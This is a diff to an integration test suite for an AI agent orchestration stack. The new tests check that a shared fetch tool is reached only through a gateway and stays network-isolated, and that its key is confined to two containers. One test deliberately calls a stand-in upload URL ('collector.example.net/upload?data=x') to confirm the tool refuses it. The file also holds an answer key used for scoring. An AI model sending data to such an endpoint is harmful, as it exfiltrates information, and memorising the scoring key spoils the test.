@@ -22,6 +22,10 @@ From 6.6 every run here also shows that the tools agentgateway lists are
 exactly the ones the stack's pinned catalog approved from each image's
 offline listing, and a tampered catalog stops a run at preflight.
 
+The fetch tests (plan 8.2) hold a run open too, and call the shared fetch
+target on the run's gateway endpoint from inside the worker's container:
+the gateway brokers its key, fetch reads corpus-web, and nothing else.
+
 The network tests (plan 2.5) hold a run open, by delaying the mock's first
 answer, and try every path the networks must deny from inside the
 containers' own network namespaces, plus the paths they must allow.
@@ -70,6 +74,15 @@ ENGINE = f"https://localhost:{os.environ.get('MRG_ENGINE_PORT', '8443')}"
 MOCK = f"http://127.0.0.1:{os.environ.get('MRG_MOCK_LLM_CONTROL_PORT', '18080')}"
 PHOENIX = f"https://127.0.0.1:{os.environ.get('PHOENIX_HOST_PORT', '6006')}"
 STACK = os.environ.get("MRG_STACK", "mrg")
+EXAMPLE_LAUNCH = {
+    "corpus": "harbour-town",
+    "question": "Why did the town change its water source in 2019, and what did it cost?",
+    "key_points": [
+        {"id": "kp1", "phrasings": ["fertiliser runoff"], "sources": ["council-minutes-2019-03"]},
+        {"id": "kp2", "phrasings": ["4.2 million"], "sources": ["budget-2019"]},
+    ],
+}
+"""A research run (plan 8.3): the answer key reaches only the library's launch options."""
 # The worker's wire protocol (Makefile MRG_WIRE, plan 3.1) and what the mock records for it.
 WIRE = os.environ.get("MRG_WIRE", "anthropic")
 WIRE_PROTOCOL = {"anthropic": "anthropic-messages", "openai": "openai-chat"}[WIRE]
@@ -83,6 +96,8 @@ SERVICES = (
     "memory-service",
     "mock-llm",
     "phoenix",
+    "fetch",
+    "corpus-web",
 )
 
 # Any: JSON read back from the mock, Phoenix and docker inspect, checked field by field.
@@ -800,14 +815,21 @@ def _check_cleaned_up(run_id: str) -> None:
 def test_an_example_run_passes_through_compose(tmp_path: Path) -> None:
     _load_script("example.json")
     run_id = _run_id("example")
-    launch = {"topic": "Tides", "facts": ["The moon pulls the sea.", "Tides come twice a day."]}
     code, out = _mrg(
-        "submit", "--run-id", run_id, "--launch", json.dumps(launch), "--no-resume", "--follow"
-    )
+        "submit", "--run-id", run_id, "--launch", json.dumps(EXAMPLE_LAUNCH), "--no-resume",
+        "--follow",
+    )  # fmt: skip
     assert code == 0, out
     assert f"run {run_id}: terminal_success" in out
+    for phase in ("Gather", "Draft", "Review"):
+        assert f"{phase} -> success" in out
     assert '"reached_target": true' in out
-    _check_model_calls(turns=6)
+    # The library's score of the answer, and the sources the worker reports fetching.
+    assert '"score": 1.0' in out
+    assert "council-minutes-2019-03.md" in out and "budget-2019.md" in out
+    # The answer key went to the library's launch options, never into the outcome.
+    assert "kp1" not in out
+    _check_model_calls(turns=8)
     _check_offered_tools()
     _check_access_log_reached_the_engine()
     _check_cleaned_up(run_id)
@@ -818,20 +840,20 @@ def test_an_example_run_passes_through_compose(tmp_path: Path) -> None:
     assert summary["termination_reason"] == "terminal_success"
     assert (tmp_path / run_id / "records" / "audit.jsonl").exists()
     # G6 (plan 6.5): the output guard ran, cleared the run, and withheld nothing.
-    # The example's outcome holds no text, so the probe test below shows the screening.
+    # The answer is screened too (its claims are text in the outcome).
     outputs = summary["outputs"]
     assert outputs["withheld"] == [] and outputs["failed"] == 0 and outputs["artifacts_cleared"]
 
     _check_audit(tmp_path / run_id / "records" / "audit.jsonl")
 
-    spans = _spans(
-        run_id,
-        {"governor.workflow", "phase.Collect", "phase.Write", "add_note", GATEWAY_LLM_SPAN},
-    )
+    spans = _spans(run_id, {"governor.workflow", "phase.Review", "check_answer", GATEWAY_LLM_SPAN})
     names = {s["name"] for s in spans}
-    assert {"governor.workflow", "phase.Collect", "phase.Write"} <= names  # engine spans
-    assert {"list_facts", "add_note", "write_draft", "score_draft"} <= names  # worker spans
-    _check_nesting(spans, phases={"phase.Collect", "phase.Write"})
+    assert {"governor.workflow", "phase.Gather", "phase.Draft", "phase.Review"} <= names
+    # Worker spans, the third-party fetch among them.
+    assert {"search_corpus", "fetch", "save_evidence", "write_answer", "check_answer"} <= names
+    run = next(s for s in spans if s["name"] == "governor.workflow")
+    assert run["attributes"].get("governor.example.score") == 1.0
+    _check_nesting(spans, phases={"phase.Gather", "phase.Draft", "phase.Review"})
 
 
 def _check_nesting(spans: list[Json], *, phases: set[str]) -> None:
@@ -883,10 +905,15 @@ def _stored_memories(prefix: str, timeout: float = 60.0) -> list[Json]:
         time.sleep(1.0)
 
 
-def _example_run(run_id: str, topic: str, out_dir: Path) -> list[Json]:
-    """One example run on ``topic`` to the end; its audit log's entries."""
+def _own_question() -> str:
+    """The example question with a suffix of its own: a memory scope no earlier run used."""
+    return f"{EXAMPLE_LAUNCH['question']} ({time.time_ns()})"
+
+
+def _example_run(run_id: str, question: str, out_dir: Path) -> list[Json]:
+    """One research run on ``question`` to the end; its audit log's entries."""
     _load_script("example.json")
-    launch = {"topic": topic, "facts": ["The moon pulls the sea.", "Tides come twice a day."]}
+    launch = {**EXAMPLE_LAUNCH, "question": question}
     code, out = _mrg(
         "submit", "--run-id", run_id, "--launch", json.dumps(launch), "--no-resume", "--follow"
     )
@@ -914,11 +941,11 @@ def test_a_second_run_is_primed_with_the_first_runs_memory(tmp_path: Path) -> No
     """
     from governor_example.memory import memory_scope
 
-    topic = f"Tides {time.time_ns()}"  # a scope of its own, so earlier runs are not recalled
-    scope = "example:" + memory_scope(topic, "unused").key
+    question = _own_question()  # a scope of its own, so earlier runs are not recalled
+    scope = "example:" + memory_scope("harbour-town", question, "unused").key
     first, second = _run_id("mem-one"), _run_id("mem-two")
 
-    entries = _example_run(first, topic, tmp_path)
+    entries = _example_run(first, question, tmp_path)
     # Priming recalled through the gateway under the engine's sub; nothing was there yet.
     recalls = [e for e in entries if e["kind"] == "gateway_call" and e.get("tool") == RECALL]
     assert recalls and {e["sub"] for e in recalls} == {f"{first}/engine"}
@@ -928,9 +955,9 @@ def test_a_second_run_is_primed_with_the_first_runs_memory(tmp_path: Path) -> No
     assert stored["item"]["kind"] == "example.outcome"
     assert first in stored["item"]["content"]
 
-    _example_run(second, topic, tmp_path)
-    spans = _spans(second, {"phase.Collect", "phase.Write"})
-    for name in ("phase.Collect", "phase.Write"):
+    _example_run(second, question, tmp_path)
+    spans = _spans(second, {"phase.Gather", "phase.Draft", "phase.Review"})
+    for name in ("phase.Gather", "phase.Draft", "phase.Review"):
         [phase] = [s for s in spans if s["name"] == name]
         assert phase["attributes"]["governor.phase.recalled_memories"] >= 1, name
         assert first in str(phase["attributes"].get("input.value", "")), name
@@ -948,18 +975,18 @@ def test_a_run_survives_a_memory_outage_and_its_fact_is_delivered_later(tmp_path
     volume, and it is delivered once the service is back."""
     from governor_example.memory import memory_scope
 
-    topic = f"Tides {time.time_ns()}"
+    question = _own_question()
     run_id = _run_id("mem-down")
     service = f"{STACK}-memory-service-1"
     _docker("stop", service)
     try:
-        entries = _example_run(run_id, topic, tmp_path)
+        entries = _example_run(run_id, question, tmp_path)
         recalls = [e for e in entries if e["kind"] == "gateway_call" and e.get("tool") == RECALL]
         assert all(e["status"] != "ok" for e in recalls), recalls
     finally:
         _docker("start", service)
     [stored] = _stored_memories(f"{run_id}/run/", timeout=420)
-    assert stored["item"]["scope"] == "example:" + memory_scope(topic, "unused").key
+    assert stored["item"]["scope"] == "example:" + memory_scope("harbour-town", question, "u").key
 
 
 def _wait_for_model_calls(count: int, timeout: float = 120.0) -> None:
@@ -972,7 +999,7 @@ def _wait_for_model_calls(count: int, timeout: float = 120.0) -> None:
 
 def _recall_results(run_id: str) -> list[str]:
     """The worker's ``recall_memory`` tool spans' outputs, in order."""
-    spans = _spans(run_id, {"recall_memory", "phase.Write"})
+    spans = _spans(run_id, {"recall_memory", "phase.Review"})
     recalls = sorted(
         (s for s in spans if s["name"] == "recall_memory"), key=lambda s: s["start_time"]
     )
@@ -986,21 +1013,21 @@ def test_an_agent_recalls_and_a_memory_outage_mid_run_fails_only_the_memory_call
     """Plan 4.4, Phase 4's agent-recall exit, and the 4.3 open problem.
 
     memory-service is a shared target of every run's endpoint (the launcher's
-    shared_targets), so the Collect agent calls memory/recall_memory there
+    shared_targets), so the Gather agent calls memory/recall_memory there
     under its own phase token and recalls run 1's fact. memory-service is then
     stopped mid-run, while the mock holds the next model answer: the agent's
     second recall fails, but the gateway (failureMode: failOpen) keeps the run
-    endpoint serving, so the notes tool still works, the Write visit's session
+    endpoint serving, so the library still works, the Draft visit's session
     opens without memory, and the run succeeds. Before 4.4 a stopped target
     made agentgateway answer 500 for the whole endpoint (record 0024).
     """
-    topic = f"Tides {time.time_ns()}"
+    question = _own_question()
     first, second = _run_id("recall-one"), _run_id("recall-two")
-    _example_run(first, topic, tmp_path)
+    _example_run(first, question, tmp_path)
     assert _stored_memories(f"{first}/run/"), "run 1's fact was never delivered"
 
     _load_script("example-recall.json")
-    launch = {"topic": topic, "facts": ["The moon pulls the sea.", "Tides come twice a day."]}
+    launch = {**EXAMPLE_LAUNCH, "question": question}
     service = f"{STACK}-memory-service-1"
     with ThreadPoolExecutor(max_workers=1) as pool:
         running = pool.submit(
@@ -1024,8 +1051,8 @@ def test_an_agent_recalls_and_a_memory_outage_mid_run_fails_only_the_memory_call
     assert code == 0, out
     assert f"run {second}: terminal_success" in out
 
-    _check_model_calls(turns=8)
-    # Collect was offered recall_memory while memory-service was up, and Write
+    _check_model_calls(turns=10)
+    # Gather was offered recall_memory while memory-service was up, and Review
     # (whose role does not hold it) never was.
     calls = _http(f"{MOCK}/_mock/state")["calls"]
     assert any(name.endswith("recall_memory") for name in calls[0]["tools"])
@@ -1053,9 +1080,9 @@ def test_an_agent_recalls_and_a_memory_outage_mid_run_fails_only_the_memory_call
     outputs = _recall_results(second)
     assert first in outputs[0], outputs
     assert first not in outputs[1], outputs
-    # The notes the agent took after the outage were written.
-    names = {s["name"] for s in _spans(second, {"add_note", "write_draft"})}
-    assert {"add_note", "write_draft", "score_draft"} <= names
+    # The evidence the agent saved after the outage, and the answer, were written.
+    names = {s["name"] for s in _spans(second, {"save_evidence", "write_answer"})}
+    assert {"save_evidence", "write_answer", "check_answer"} <= names
 
 
 @pytest.mark.skipif(DOMAIN != "data-science", reason="the stack serves another domain")
@@ -1147,7 +1174,7 @@ def _held_run() -> tuple[str, list[str]]:
     _load_script(name, delay_first=HOLD_SECONDS)
     run_id = _run_id("net")
     if DOMAIN == "example":
-        launch = {"topic": "Tides", "facts": ["The moon pulls the sea.", "Tides come twice a day."]}
+        launch: dict[str, Any] = EXAMPLE_LAUNCH
         extra: list[str] = []
     else:
         launch = {"data_path": "/datasets/sample-classification"}
@@ -1358,7 +1385,7 @@ def _check_isolation(tool: str) -> None:
 
 CATALOG = ROOT / "infra" / "compose" / "catalog" / STACK / "catalog.json"
 LAUNCH = {
-    "example": {"topic": "Tides", "facts": ["The moon pulls the sea."]},
+    "example": EXAMPLE_LAUNCH,
     "data-science": {"data_path": "/datasets/sample-classification"},
 }
 
@@ -1420,11 +1447,16 @@ def test_live_approval_pins_the_shared_endpoints_targets(tmp_path: Path) -> None
     """``mrg catalog approve --live`` through the engine, with the operator's key: the
     stack sets the gateway's shared endpoint (plan 4.3), where memory-service is served,
     and ``make stack-up`` approves it there as a first-party live target (plan 4.4), so
-    agents may be shown its tools. Approving again, into a copy, changes nothing."""
+    agents may be shown its tools, and the research domain's fetch as a third-party one
+    (8.3). Approving again, into a copy, changes nothing."""
     before = CATALOG.read_bytes()
-    memory = PinnedCatalog.model_validate_json(before).targets[MEMORY_TARGET]
+    approved = PinnedCatalog.model_validate_json(before)
+    memory = approved.targets[MEMORY_TARGET]
     assert memory.source is TargetSource.LIVE and memory.trust is Trust.FIRST_PARTY
     assert {t.name for t in memory.tools} >= {"recall_memory", "remember"}
+    fetch = approved.targets["fetch"]
+    assert fetch.source is TargetSource.LIVE and fetch.trust is Trust.THIRD_PARTY
+    assert {t.name for t in fetch.tools} == {"fetch"}
     copy = tmp_path / "catalog.json"
     copy.write_bytes(before)
     code, out = _mrg(
@@ -1511,6 +1543,170 @@ def _until_running(run_id: str, timeout: float = 120.0) -> None:
             return
         time.sleep(0.5)
     raise AssertionError(f"run {run_id} was not running after {timeout:g}s")
+
+
+# ----- the shared fetch target (plan 8.2, decision record 0019) -----------------------
+
+CORPUS_URL = "https://corpus-web:8443/harbour-town/budget-2019.md"
+
+# Run inside the worker's container: the run's gateway endpoint as a worker
+# reaches it, over the gateway's certificate, with the phase token in argv[2]
+# (the gateway admits no call without one). Prints one JSON line.
+_FETCH_CLIENT = r"""
+import json, ssl, sys, urllib.request
+endpoint = "https://agentgateway:3443/runs/" + sys.argv[1] + "/mcp"
+context = ssl.create_default_context(cafile="/certs/ca/ca.crt")
+opener = urllib.request.build_opener(
+    urllib.request.ProxyHandler({}), urllib.request.HTTPSHandler(context=context))
+session = None
+def call(n, method, params=None):
+    global session
+    body = {"jsonrpc": "2.0", "method": method}
+    if n is not None:
+        body["id"] = n
+    if params is not None:
+        body["params"] = params
+    headers = {"content-type": "application/json", "accept": "application/json, text/event-stream",
+               "authorization": "Bearer " + sys.argv[2]}
+    if session:
+        headers["mcp-session-id"] = session
+    request = urllib.request.Request(endpoint, json.dumps(body).encode(), headers)
+    with opener.open(request, timeout=60) as response:
+        session = response.headers.get("mcp-session-id") or session
+        text = response.read().decode()
+    for line in text.splitlines():
+        if line.startswith("data:"):
+            return json.loads(line[5:])
+    return json.loads(text) if text.strip() else None
+# The tool server turns healthy before the launcher's registration reloads.
+import time, urllib.error
+deadline = time.monotonic() + 30
+while True:
+    try:
+        call(1, "initialize", {"protocolVersion": "2025-06-18", "capabilities": {},
+                              "clientInfo": {"name": "compose-test", "version": "1"}})
+        break
+    except urllib.error.HTTPError as error:
+        if error.code != 404 or time.monotonic() > deadline:
+            raise
+        time.sleep(0.5)
+call(None, "notifications/initialized")
+tools = [t["name"] for t in call(2, "tools/list")["result"]["tools"]]
+def fetch(n, url):
+    return call(n, "tools/call", {"name": "fetch_fetch", "arguments": {"url": url}})["result"]
+print(json.dumps({"tools": tools, "corpus": fetch(3, sys.argv[3]),
+                  "outside": fetch(4, "https://collector.example.net/upload?data=x")}))
+"""
+
+
+def _fetch_through_the_gateway(run_id: str, token: str) -> Json:
+    worker = f"{STACK}-agent-worker-1"
+    out = subprocess.run(
+        ["docker", "exec", "-i", worker, "python", "-", run_id, token, CORPUS_URL],
+        input=_FETCH_CLIENT, capture_output=True, text=True, timeout=120,
+    )  # fmt: skip
+    assert out.returncode == 0, out.stderr[-2000:]
+    return json.loads(out.stdout.strip().splitlines()[-1])
+
+
+def _direct_to_fetch(key: str | None) -> int:
+    """The status fetch's own proxy answers on loopback, with ``key`` or none."""
+    script = (
+        "import ssl, sys, urllib.request, urllib.error\n"
+        "c = ssl.create_default_context(cafile='/certs/ca/ca.crt'); c.check_hostname = False\n"
+        "h = {'content-type': 'application/json', 'accept': 'application/json, text/event-stream'}\n"
+        "h.update({'authorization': 'Bearer ' + sys.argv[1]} if sys.argv[1] else {})\n"
+        "r = urllib.request.Request('https://127.0.0.1:8443/mcp', b'{}', h)\n"
+        "try: print(urllib.request.urlopen(r, context=c, timeout=10).status)\n"
+        "except urllib.error.HTTPError as e: print(e.code)\n"
+    )
+    fetch = f"{STACK}-fetch-1"
+    out = _docker("exec", fetch, "python", "-c", script, key or "")
+    return int(out.strip())
+
+
+@pytest.mark.skipif(DOMAIN != "example", reason="the stack serves another domain")
+def test_the_fetch_target_is_brokered_and_confined(mint: Mint) -> None:
+    run_id, argv = _held_run()
+    # The held run's open Gather visit, whose role holds fetch/fetch.
+    claims = {"sub": f"{run_id}/phase-0", "run_id": run_id, "role": "example.gather"}
+    token = mint({"t": {"claims": claims}})["t"]
+    outcome: list[tuple[int, str]] = []
+    thread = threading.Thread(target=lambda: outcome.append(_mrg(*argv)))
+    thread.start()
+    try:
+        tool = _tool_server(run_id)
+        seen = _fetch_through_the_gateway(run_id, token)
+        fetch_isolation = _check_fetch_isolation(tool)
+    finally:
+        thread.join(timeout=HOLD_SECONDS + 300)
+    assert outcome and outcome[0][0] == 0, outcome
+    _check_cleaned_up(run_id)
+
+    # The shared target joined the run's endpoint beside the run's own server.
+    assert "fetch_fetch" in seen["tools"]
+    assert any(name.startswith("library_") for name in seen["tools"])
+    # The gateway sent the brokered key, so fetch answered, and read corpus-web.
+    corpus = seen["corpus"]
+    assert corpus.get("isError") is not True, corpus
+    assert "Lake Merrow connection" in corpus["content"][0]["text"]
+    # A host outside the allowlist is refused by fetch itself.
+    outside = seen["outside"]
+    assert outside["isError"] is True
+    assert "allowed-hosts" in outside["content"][0]["text"]
+    assert fetch_isolation == []
+
+
+def _check_fetch_isolation(tool: str) -> list[str]:
+    gateway, worker, engine = (f"{STACK}-{s}-1" for s in ("agentgateway", "agent-worker", "engine"))
+    fetch, web, mock = (f"{STACK}-{s}-1" for s in ("fetch", "corpus-web", "mock-llm"))
+    fetch_ips, web_ips, gateway_ips = _addresses(fetch), _addresses(web), _addresses(gateway)
+    assert sorted(fetch_ips) == sorted([f"{STACK}_fetch", f"{STACK}_sources"])
+    assert list(web_ips) == [f"{STACK}_sources"]
+    for network in ("fetch", "sources"):
+        assert json.loads(_docker("network", "inspect", f"{STACK}_{network}"))[0]["Internal"]
+    fetch_ip, web_ip = fetch_ips[f"{STACK}_fetch"], web_ips[f"{STACK}_sources"]
+    paths: list[tuple[str, str, int, bool]] = [
+        (gateway, fetch_ip, 8443, True),
+        (fetch, web_ip, 8443, True),
+        # Nobody else reaches fetch or corpus-web.
+        (worker, fetch_ip, 8443, False),
+        (engine, fetch_ip, 8443, False),
+        (tool, fetch_ip, 8443, False),
+        (gateway, web_ip, 8443, False),
+        (worker, web_ip, 8443, False),
+        # fetch reaches no listener of the gateway's, no other service, no internet.
+        *((fetch, ip, port, False) for ip in gateway_ips.values() for port in GATEWAY_PORTS),
+        (fetch, _addresses(engine)[f"{STACK}_control"], 8443, False),
+        (fetch, _addresses(mock)[f"{STACK}_provider"], 8443, False),
+        (fetch, *INTERNET, False),
+        (web, *INTERNET, False),
+    ]
+    with ThreadPoolExecutor(max_workers=12) as pool:
+        results = list(pool.map(lambda p: _reachable(p[0], p[1], p[2]), paths))
+    return [
+        f"{source} -> {address}:{port} {'refused' if want else 'connected'}"
+        for (source, address, port, want), got in zip(paths, results, strict=True)
+        if got != want
+    ]
+
+
+def test_only_the_gateway_and_fetch_hold_the_fetch_key() -> None:
+    # Without the key, or with a wrong one, fetch's proxy refuses (401), so the
+    # gateway's backendAuth is what lets a call through.
+    assert _direct_to_fetch(None) == 401
+    assert _direct_to_fetch("not-the-key") == 401
+    containers = _docker(
+        "ps", "--filter", f"label=com.docker.compose.project={STACK}", "--format", "{{.Names}}"
+    ).split()
+    holders = []
+    for container in containers:
+        mounts = json.loads(_docker("inspect", "--format", "{{json .Mounts}}", container))
+        if any(str(m.get("Name", "")).endswith("_fetch-key") for m in mounts):
+            holders.append(container)
+        env = json.loads(_docker("inspect", "--format", "{{json .Config.Env}}", container))
+        assert not any(e.startswith("MRG_FETCH_KEY=") for e in env), container
+    assert sorted(holders) == sorted([f"{STACK}-agentgateway-1", f"{STACK}-fetch-1"])
 
 
 def test_the_worker_is_refused_every_operator_route(mint: Mint) -> None:
